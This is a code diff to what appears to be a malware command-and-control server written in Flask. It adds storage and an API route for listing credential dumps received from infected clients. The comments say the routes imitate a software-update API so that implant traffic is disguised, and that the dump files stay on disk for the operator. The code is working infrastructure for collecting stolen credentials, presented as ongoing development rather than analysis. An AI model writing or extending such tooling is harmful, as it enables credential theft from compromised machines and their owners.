@@ -10,6 +10,7 @@ from controller.protocol import (
     CommandResult, UploadChunkRequest, UploadResponse,
 )
 from config.settings import MAX_CONTENT_LENGTH
+from controller.cred_store import CredStore
 
 app = Flask(__name__)
 app.config["MAX_CONTENT_LENGTH"] = MAX_CONTENT_LENGTH
@@ -17,6 +18,7 @@ app.config["MAX_CONTENT_LENGTH"] = MAX_CONTENT_LENGTH
 manager = None
 command_manager = None
 upload_manager = None
+cred_store = None
 
 # Reponses en UTF-8 brut. Sans ceci, Flask echappe le non-ASCII en \uXXXX :
 # les commandes accentuees (chemins de fichiers) reviennent sous forme
@@ -30,11 +32,12 @@ HOLD_MIN_SECONDS = 20.0
 HOLD_MAX_SECONDS = 35.0
 
 def setup_network(client_manager_instance, command_manager_instance,
-                  upload_manager_instance):
-    global manager, command_manager, upload_manager
+                  upload_manager_instance, cred_store_instance=None):
+    global manager, command_manager, upload_manager, cred_store
     manager = client_manager_instance
     command_manager = command_manager_instance
     upload_manager = upload_manager_instance
+    cred_store = cred_store_instance or CredStore()
 
 # Les routes "api/v2" imitent une API de mise a jour cote implant ; les routes
 # courtes restent exposees pour ne pas casser les anciens clients.
@@ -212,3 +215,33 @@ def network_check(url, timeout):
             return False, f"HTTP Error: {r.status_code}"
     except requests.exceptions.RequestException as e:
         return False, f"Network check failed: {e}"
+
+# --- cred dumps -------------------------------------------------------------
+
+@app.route("/api/v2/updates/cred/<client_id>", methods=["GET"])
+def list_cred(client_id):
+    """Liste les dumps de credentials recus pour un client.
+
+    Retourne un JSON avec la liste des upload_id + metadonnees (mode, size,
+    sha256, recorded_at, parsed). Le fichier .dmp lui-meme n'est pas expose
+    via cette route : il reste sur disque, accessible par l'operateur.
+    """
+    session_token = request.headers.get("X-Session-Token")
+    if not session_token:
+        return jsonify({"error": "Missing session token"}), 401
+
+    token_client = manager.get_client_id_by_token(session_token)
+    if not token_client:
+        return jsonify({"error": "Unauthorized"}), 401
+    if token_client != client_id:
+        return jsonify({"error": "Forbidden"}), 403
+
+    if not manager.verify_session(client_id=client_id, session_token=session_token):
+        return jsonify({"error": "Session token is invalid"}), 401
+
+    records = cred_store.list_by_client(client_id)
+    return jsonify({
+        "client_id": client_id,
+        "count": len(records),
+        "dumps": [r.to_dict() for r in records],
+    }), 200
